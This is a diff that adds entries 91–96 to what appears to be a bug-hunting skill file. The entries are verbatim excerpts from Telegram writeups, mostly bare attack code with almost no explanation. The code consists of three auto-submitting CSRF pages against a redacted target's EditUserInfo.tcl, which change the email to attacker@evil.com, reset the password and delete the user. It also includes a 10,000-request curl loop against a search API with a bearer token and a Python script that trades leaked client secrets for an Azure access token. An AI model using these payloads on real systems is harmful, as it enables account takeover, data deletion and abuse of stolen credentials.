@@ -1445,3 +1445,138 @@ This skill applies when you observe:
 - A `Location` header in a 3xx response that echoes a request parameter
 - An OAuth/SSO flow with a `redirect_uri`/`return_to`-style parameter
 ```
+
+## 91. From Shodan Recon to Multiple Security Flaws in the Same Program
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /EditUserInfo.tcl HTTP/1.1
+Host: [redacted].it.target.com
+Cookie: <Cookie>
+Content-Length: 155
+Cache-Control: max-age=0
+Origin: https://[redacted].it.target.com
+Content-Type: application/x-www-form-urlencoded
+Upgrade-Insecure-Requests: 1
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Sec-Fetch-Site: same-origin
+Sec-Fetch-Mode: navigate
+Sec-Fetch-User: ?1
+Sec-Fetch-Dest: document
+Referer: https://[redacted].it.target.com/EditUserInfo.tcl
+Accept-Encoding: gzip, deflate, br
+Accept-Language: en-US,en;q=0.9,ar;q=0.8,ak;q=0.7
+Priority: u=0, i
+Connection: keep-alive
+login=<login_name>&user_mode=external&user_name=<user_name>&company=<company>&customer_id=<customer_id>&phone=<phone_number>&fax=&email=<email>&update_user=Update+%C2%BB
+```
+
+## 92. From Shodan Recon to Multiple Security Flaws in the Same Program
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<html>
+ <body>
+  <form method="POST" action="https://[redacted].it.target.com/EditUserInfo.tcl">
+   <input type="hidden" name="login" value=""/>
+   <input type="hidden" name="user_mode" value="external"/>
+   <input type="hidden" name="user_name" value="attacker"/>
+   <input type="hidden" name="company" value="company"/>
+   <input type="hidden" name="customer_id" value="1234"/>
+   <input type="hidden" name="phone" value="123456789"/>
+   <input type="hidden" name="fax" value="451324"/>
+   <input type="hidden" name="email" value="attacker@evil.com"/>
+   <input type="hidden" name="update_user" value="Update+%C2%BB"/>
+  </form>
+  <script>
+      document.forms[0].submit();
+  </script>
+ </body>
+<html>
+```
+
+## 93. From Shodan Recon to Multiple Security Flaws in the Same Program
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<html>
+ <body>
+  <form method="POST" action="https://[redacted].it.target.com/EditUserInfo.tcl">
+   <input type="hidden" name="login" value="attacker"/>
+   <input type="hidden" name="password" value="attacker"/>
+   <input type="hidden" name="password2" value="attacker"/>
+   <input type="hidden" name="change_password" value="Change+Password+%C2%BB"/>
+  </form>
+  <script>
+      document.forms[0].submit();
+  </script>
+ </body>
+<html>
+```
+
+## 94. From Shodan Recon to Multiple Security Flaws in the Same Program
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<html>
+ <body>
+  <form method="POST" action="https://[redacted].it.target.com/EditUserInfo.tcl">
+   <input type="hidden" name="login" value="attacker"/>
+   <input type="hidden" name="user_mode" value="external"/>
+   <input type="hidden" name="user_name" value="attacker"/>
+   <input type="hidden" name="company" value="company"/>
+   <input type="hidden" name="customer_id" value="123"/>
+   <input type="hidden" name="phone" value="123456789"/>
+   <input type="hidden" name="fax" value="436"/>
+   <input type="hidden" name="email" value="attacker@evil.com"/>
+   <input type="hidden" name="delete_user" value="Delete+%C2%BB"/>
+  </form>
+  <script>
+      document.forms[0].submit();
+  </script>
+ </body>
+<html>
+```
+
+## 95. How I Hacked an Entire Company’s IT Infrastructure by Uncovering a Critical Bug Through Effective…
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+for i in {1..10000}; do
+  curl -X GET "https://platform.cloud.coveo.com/rest/search/v2?organizationId={clientId}&q=*" \
+    -H "Authorization: Bearer {accesstoken}" \
+    -H "Content-Type: application/json";
+done
+```
+
+## 96. How I Hacked an Entire Company’s IT Infrastructure by Uncovering a Critical Bug Through Effective…
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+import requests
+# Define the authentication parameters
+tenant_id = "{tenant_id}"
+client_id = "{client_id}"
+client_secret = "{client_secret}"
+scope = "https://sub.cloudapp.domain.com/.default"
+# URL to get the OAuth token
+token_url = f"https://login.microsoftonline.com/{tenant_id}/oauth2/v2.0/token"
+# Define the request payload
+payload = {
+    "grant_type": "client_credentials",
+    "client_id": client_id,
+    "client_secret": client_secret,
+    "scope": scope
+}
+# Make a POST request to get the token
+response = requests.post(token_url, data=payload)
+# Check if the request was successful
+if response.status_code == 200:
+    # Parse the JSON response
+    token_response = response.json()
+    access_token = token_response.get("access_token")
+    print("Access Token:", access_token)
+else:
+    # If the request failed, print the error
+    print("Failed to get the access token:", response.status_code, response.text)
+```
